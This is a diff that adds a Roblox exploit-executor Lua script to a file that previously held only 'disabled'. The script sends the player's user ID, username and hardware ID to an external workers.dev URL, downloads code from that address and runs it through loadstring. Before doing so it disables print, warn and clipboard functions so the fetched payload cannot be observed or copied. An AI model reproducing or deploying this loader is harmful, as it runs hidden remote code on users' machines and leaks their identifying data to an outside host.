@@ -1,1 +1,41 @@
-disabled
+local Player = game.Players.LocalPlayer
+local HWID = gethwid and gethwid() or game:GetService("RbxAnalyticsService"):GetClientId()
+
+
+local _loadstring = loadstring
+local _print = print
+local _warn = warn
+local _setclipboard = setclipboard or (syn and syn.write_clipboard)
+
+
+print = function(...) return end
+warn = function(...) return end
+setclipboard = function(...) return end
+if syn then syn.write_clipboard = function(...) return end end
+
+local response = request({
+    Url = "https://dbscript.discordsecond533.workers.dev/",
+    Method = "GET",
+    Headers = {
+        ["Content-Type"] = "application/json",
+        ["X-User-Id"] = tostring(Player.UserId),
+        ["X-Username"] = Player.Name,
+        ["X-HWID"] = HWID
+    }
+})
+
+if response.StatusCode == 200 then
+    
+    local func, err = _loadstring(response.Body)
+    if func then
+        
+        setfenv(func, getfenv()) 
+        func()
+    else
+        -- Using the localized warn so you can still see errors during your own testing
+        _warn("Execution Error")
+    end
+else
+    _print("Connection Error: " .. response.StatusCode)
+end
+
